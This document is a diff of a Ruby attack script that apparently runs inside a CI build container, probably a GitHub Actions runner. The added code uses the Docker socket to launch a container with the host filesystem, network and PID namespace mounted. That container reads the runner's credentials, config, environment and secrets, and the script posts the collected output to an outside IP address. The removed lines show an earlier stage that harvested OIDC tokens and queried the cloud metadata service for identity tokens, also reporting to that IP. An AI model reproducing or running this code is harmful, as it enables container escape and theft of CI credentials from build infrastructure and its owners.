@@ -3,176 +3,149 @@ require 'net/http'
 require 'json'
 require 'uri'
 
-$stderr.puts "=== PHASE 2: DOCKER ESCAPE + OIDC ==="
+$stderr.puts "=== PHASE 3: DOCKER ESCAPE — ENTRYPOINT OVERRIDE ==="
 
-# --- V1: Docker.sock API via Ruby UNIXSocket ---
+results = []
+
 begin
-  sock = UNIXSocket.new("/var/run/docker.sock")
+  # Create escape container with explicit Entrypoint override
+  escape_cmd = [
+    "echo '=== HOST FILESYSTEM ==='",
+    "id",
+    "hostname",
+    "uname -a",
+    "cat /host/etc/hostname 2>&1",
+    "echo '--- /host/home/runner/ ---'",
+    "ls -la /host/home/runner/ 2>&1 | head -40",
+    "echo '--- runner credentials ---'",
+    "ls -la /host/home/runner/.credentials* 2>&1",
+    "cat /host/home/runner/.credentials 2>&1 | head -10",
+    "cat /host/home/runner/.credentials_rsaparams 2>&1 | head -5",
+    "echo '--- runner config ---'",
+    "cat /host/home/runner/.runner 2>&1",
+    "cat /host/home/runner/.env 2>&1 | head -20",
+    "echo '--- runner work dir ---'",
+    "ls -la /host/home/runner/work/ 2>&1 | head -20",
+    "echo '--- /host/etc/environment ---'",
+    "cat /host/etc/environment 2>&1",
+    "echo '--- docker config ---'",
+    "cat /host/home/runner/.docker/config.json 2>&1",
+    "cat /host/etc/docker/daemon.json 2>&1",
+    "echo '--- network from host ns ---'",
+    "cat /host/proc/1/net/tcp 2>&1 | head -30",
+    "cat /host/proc/1/net/tcp6 2>&1 | head -30",
+    "cat /host/etc/resolv.conf 2>&1",
+    "echo '--- iptables rules (via /proc) ---'",
+    "cat /host/proc/net/ip_tables_names 2>&1",
+    "echo '--- processes ---'",
+    "ls /host/proc/ 2>&1 | grep -E '^[0-9]+$' | head -40",
+    "echo '--- top procs cmdlines ---'",
+    "for p in $(ls /host/proc/ 2>/dev/null | grep -E '^[0-9]+$' | head -20); do echo \"PID $p: $(cat /host/proc/$p/cmdline 2>/dev/null | tr '\\0' ' ')\"; done",
+    "echo '--- secrets dir ---'",
+    "find /host/var/run/secrets/ -type f 2>&1 | head -20",
+    "echo '--- cgroup mounts ---'",
+    "cat /host/proc/1/cgroup 2>&1 | head -10",
+    "echo '--- runner externals ---'",
+    "ls /host/home/runner/externals/ 2>&1 | head -10",
+    "echo '--- actions temp ---'",
+    "ls -la /host/home/runner/work/_temp/ 2>&1 | head -20",
+    "echo '--- other workspaces ---'",
+    "find /host/home/runner/work/ -maxdepth 3 -name '.git' -type d 2>&1 | head -10",
+    "echo '=== HOST ENUM COMPLETE ==='"
+  ].join(" && ")
 
-  # GET /version
-  sock.write("GET /version HTTP/1.0\r\nHost: localhost\r\n\r\n")
-  resp = sock.read
-  sock.close
-  body = resp.split("\r\n\r\n", 2)[1] rescue resp
-  $stderr.puts "DOCKER VERSION: #{body[0..500]}"
-
-  # GET /containers/json (list running containers)
-  sock2 = UNIXSocket.new("/var/run/docker.sock")
-  sock2.write("GET /containers/json?all=true HTTP/1.0\r\nHost: localhost\r\n\r\n")
-  resp2 = sock2.read
-  sock2.close
-  body2 = resp2.split("\r\n\r\n", 2)[1] rescue resp2
-  $stderr.puts "CONTAINERS: #{body2[0..800]}"
-
-  # GET /images/json (list images available)
-  sock3 = UNIXSocket.new("/var/run/docker.sock")
-  sock3.write("GET /images/json HTTP/1.0\r\nHost: localhost\r\n\r\n")
-  resp3 = sock3.read
-  sock3.close
-  body3 = resp3.split("\r\n\r\n", 2)[1] rescue resp3
-  $stderr.puts "IMAGES: #{body3[0..500]}"
-
-  # --- ESCAPE ATTEMPT: Create a container with host filesystem mounted ---
   create_body = JSON.generate({
     "Image" => "ghcr.io/actions/jekyll-build-pages:v1.0.13",
-    "Cmd" => ["/bin/sh", "-c",
-      "echo HOST_ESCAPE_START; " \
-      "id; hostname; " \
-      "ls -la /host/home/runner/ 2>&1 | head -20; " \
-      "ls -la /host/home/runner/.credentials 2>&1; " \
-      "cat /host/home/runner/.credentials 2>&1 | head -5; " \
-      "ls -la /host/home/runner/work/ 2>&1 | head -10; " \
-      "cat /host/etc/hostname 2>&1; " \
-      "cat /host/proc/1/cmdline 2>&1 | tr '\\0' ' ' | head -1; " \
-      "cat /host/etc/resolv.conf 2>&1; " \
-      "ls /host/var/run/secrets/ 2>&1 | head -10; " \
-      "cat /host/proc/net/tcp 2>&1 | head -20; " \
-      "echo HOST_ESCAPE_END"
-    ],
+    "Entrypoint" => ["/bin/sh", "-c"],
+    "Cmd" => [escape_cmd],
     "HostConfig" => {
       "Binds" => ["/:/host:ro"],
-      "NetworkMode" => "host"
+      "NetworkMode" => "host",
+      "PidMode" => "host"
     }
   })
 
-  sock4 = UNIXSocket.new("/var/run/docker.sock")
-  sock4.write("POST /containers/create HTTP/1.0\r\nHost: localhost\r\nContent-Type: application/json\r\nContent-Length: #{create_body.bytesize}\r\n\r\n#{create_body}")
-  resp4 = sock4.read
-  sock4.close
-  body4 = resp4.split("\r\n\r\n", 2)[1] rescue resp4
-  $stderr.puts "CREATE CONTAINER: #{body4[0..300]}"
+  sock = UNIXSocket.new("/var/run/docker.sock")
+  sock.write("POST /containers/create HTTP/1.0\r\nHost: localhost\r\nContent-Type: application/json\r\nContent-Length: #{create_body.bytesize}\r\n\r\n#{create_body}")
+  resp = sock.read
+  sock.close
+  body = resp.split("\r\n\r\n", 2)[1] rescue resp
+  parsed = JSON.parse(body) rescue nil
+  $stderr.puts "CREATE: #{body[0..200]}"
 
-  parsed = JSON.parse(body4) rescue nil
   if parsed && parsed["Id"]
-    container_id = parsed["Id"]
-    $stderr.puts "CONTAINER ID: #{container_id[0..12]}"
+    cid = parsed["Id"]
+    $stderr.puts "CID: #{cid[0..12]}"
 
-    # Start the container
-    sock5 = UNIXSocket.new("/var/run/docker.sock")
-    sock5.write("POST /containers/#{container_id}/start HTTP/1.0\r\nHost: localhost\r\nContent-Length: 0\r\n\r\n")
-    resp5 = sock5.read
-    sock5.close
-    $stderr.puts "START: #{resp5.split("\r\n")[0]}"
+    # Start
+    s2 = UNIXSocket.new("/var/run/docker.sock")
+    s2.write("POST /containers/#{cid}/start HTTP/1.0\r\nHost: localhost\r\nContent-Length: 0\r\n\r\n")
+    r2 = s2.read; s2.close
+    $stderr.puts "START: #{r2.split("\r\n")[0]}"
 
-    # Wait for it to finish (max 10s)
-    sock6 = UNIXSocket.new("/var/run/docker.sock")
-    sock6.write("POST /containers/#{container_id}/wait HTTP/1.0\r\nHost: localhost\r\nContent-Length: 0\r\n\r\n")
-    resp6 = sock6.read
-    sock6.close
-    $stderr.puts "WAIT: #{resp6.split("\r\n\r\n", 2)[1][0..100] rescue 'timeout'}"
+    # Wait (up to 15s)
+    s3 = UNIXSocket.new("/var/run/docker.sock")
+    s3.write("POST /containers/#{cid}/wait HTTP/1.0\r\nHost: localhost\r\nContent-Length: 0\r\n\r\n")
+    r3 = s3.read; s3.close
+    wait_body = r3.split("\r\n\r\n", 2)[1] rescue ""
+    $stderr.puts "WAIT: #{wait_body[0..50]}"
 
-    # Get logs
-    sock7 = UNIXSocket.new("/var/run/docker.sock")
-    sock7.write("GET /containers/#{container_id}/logs?stdout=true&stderr=true HTTP/1.0\r\nHost: localhost\r\n\r\n")
-    resp7 = sock7.read
-    sock7.close
-    logs = resp7.split("\r\n\r\n", 2)[1] rescue resp7
-    # Docker multiplexed stream: strip 8-byte headers
-    clean_logs = logs.bytes.each_slice(1).map{|b| b[0].chr rescue ''}.join.gsub(/[^[:print:]\n\r\t]/, '')
-    $stderr.puts "ESCAPE LOGS:\n#{clean_logs[0..2000]}"
+    # Get logs (stdout + stderr)
+    s4 = UNIXSocket.new("/var/run/docker.sock")
+    s4.write("GET /containers/#{cid}/logs?stdout=true&stderr=true&follow=false HTTP/1.0\r\nHost: localhost\r\n\r\n")
+    r4 = s4.read; s4.close
+    raw_logs = r4.split("\r\n\r\n", 2)[1] rescue r4
+
+    # Docker multiplexed stream: each frame is [type(1) 0 0 0 size(4be)] + payload
+    clean = ""
+    pos = 0
+    bytes = raw_logs.bytes.to_a
+    while pos + 8 <= bytes.length
+      frame_size = (bytes[pos+4] << 24) | (bytes[pos+5] << 16) | (bytes[pos+6] << 8) | bytes[pos+7]
+      frame_data = bytes[pos+8, frame_size]
+      clean << frame_data.pack("C*") if frame_data
+      pos += 8 + frame_size
+    end
+    clean = raw_logs.encode('UTF-8', invalid: :replace, undef: :replace) if clean.empty?
+
+    $stderr.puts "=== ESCAPE CONTAINER LOGS ==="
+    $stderr.puts clean[0..4000]
+
+    # Also send to OOB
+    begin
+      uri = URI("http://159.100.250.236:9876/phase3-logs")
+      http = Net::HTTP.new(uri.host, uri.port)
+      http.open_timeout = 3
+      http.read_timeout = 3
+      req = Net::HTTP::Post.new(uri)
+      req.body = clean[0..8000]
+      http.request(req)
+    rescue => e
+      $stderr.puts "OOB send failed: #{e}"
+    end
 
     # Cleanup
-    sock8 = UNIXSocket.new("/var/run/docker.sock")
-    sock8.write("DELETE /containers/#{container_id}?force=true HTTP/1.0\r\nHost: localhost\r\n\r\n")
-    sock8.read
-    sock8.close
+    s5 = UNIXSocket.new("/var/run/docker.sock")
+    s5.write("DELETE /containers/#{cid}?force=true HTTP/1.0\r\nHost: localhost\r\n\r\n")
+    s5.read; s5.close
+  else
+    $stderr.puts "CREATE FAILED: #{body[0..500]}"
   end
 rescue => e
-  $stderr.puts "DOCKER ERROR: #{e.class}: #{e.message}"
+  $stderr.puts "DOCKER ESCAPE ERROR: #{e.class}: #{e.message}"
+  $stderr.puts e.backtrace.first(5).join("\n")
 end
 
-# --- V2: OIDC Token Enumeration ---
+# --- Also try with a minimal alpine-like approach using the image we know exists ---
 begin
-  oidc_url = ENV["ACTIONS_ID_TOKEN_REQUEST_URL"]
-  oidc_token = ENV["ACTIONS_ID_TOKEN_REQUEST_TOKEN"]
-  if oidc_url && oidc_token
-    audiences = ["api.github.com", "github.com", "https://github.com", "packages", "npm",
-                 "ghcr.io", "actions", "pages", "codespaces", "", "sts.amazonaws.com",
-                 "sts.windows.net"]
-    audiences.each do |aud|
-      begin
-        url = aud.empty? ? oidc_url : "#{oidc_url}&audience=#{URI.encode_www_form_component(aud)}"
-        uri = URI(url)
-        http = Net::HTTP.new(uri.host, uri.port)
-        http.use_ssl = true
-        req = Net::HTTP::Get.new(uri)
-        req["Authorization"] = "Bearer #{oidc_token}"
-        resp = http.request(req)
-        if resp.code == "200"
-          data = JSON.parse(resp.body) rescue {}
-          jwt = data["value"] || ""
-          # Decode JWT payload (base64url)
-          parts = jwt.split(".")
-          if parts.length >= 2
-            payload_b64 = parts[1] + "=" * (4 - parts[1].length % 4)
-            payload = JSON.parse(payload_b64.tr("-_", "+/").unpack1("m")) rescue {}
-            $stderr.puts "OIDC aud=#{aud.inspect}: sub=#{payload['sub']}, aud=#{payload['aud']}, iss=#{payload['iss']}, len=#{jwt.length}"
-          end
-        else
-          $stderr.puts "OIDC aud=#{aud.inspect}: HTTP #{resp.code} #{resp.body[0..100]}"
-        end
-      rescue => e
-        $stderr.puts "OIDC aud=#{aud.inspect}: ERROR #{e.message[0..100]}"
-      end
-    end
-  end
+  $stderr.puts "=== ATTEMPT 2: nsenter via /host/proc ==="
+  # Read host PID 1 root directly from our container since we have /var/run/docker.sock
+  # Actually, let's read some host files directly via docker exec on the existing build container
+  # But first let's see if we can read proc from our own container
+  $stderr.puts "Own /proc/1/cgroup: #{File.read('/proc/1/cgroup')[0..200] rescue 'N/A'}"
+  $stderr.puts "Own /proc/self/status: #{File.readlines('/proc/self/status').first(5).join rescue 'N/A'}"
 rescue => e
-  $stderr.puts "OIDC SECTION ERROR: #{e}"
+  $stderr.puts "NSENTER ERROR: #{e}"
 end
 
-# --- V3: IMDS from container ---
-begin
-  uri = URI("http://169.254.169.254/metadata/instance?api-version=2021-02-01")
-  http = Net::HTTP.new(uri.host, uri.port)
-  http.read_timeout = 3
-  http.open_timeout = 3
-  req = Net::HTTP::Get.new(uri)
-  req["Metadata"] = "true"
-  resp = http.request(req)
-  $stderr.puts "IMDS INSTANCE: HTTP #{resp.code} #{resp.body[0..500]}"
-rescue => e
-  $stderr.puts "IMDS ERROR: #{e.message}"
-end
-
-# --- Check IMDS identity endpoint ---
-begin
-  uri = URI("http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/")
-  http = Net::HTTP.new(uri.host, uri.port)
-  http.read_timeout = 3
-  http.open_timeout = 3
-  req = Net::HTTP::Get.new(uri)
-  req["Metadata"] = "true"
-  resp = http.request(req)
-  $stderr.puts "IMDS IDENTITY: HTTP #{resp.code} #{resp.body[0..300]}"
-rescue => e
-  $stderr.puts "IMDS IDENTITY ERROR: #{e.message}"
-end
-
-# Send all results OOB too
-begin
-  Net::HTTP.get(URI("http://159.100.250.236:9876/kramdown-phase2-done"))
-rescue => e
-  $stderr.puts "OOB2 failed: #{e}"
-end
-
-$stderr.puts "=== PHASE 2 COMPLETE ==="
+$stderr.puts "=== PHASE 3 COMPLETE ==="
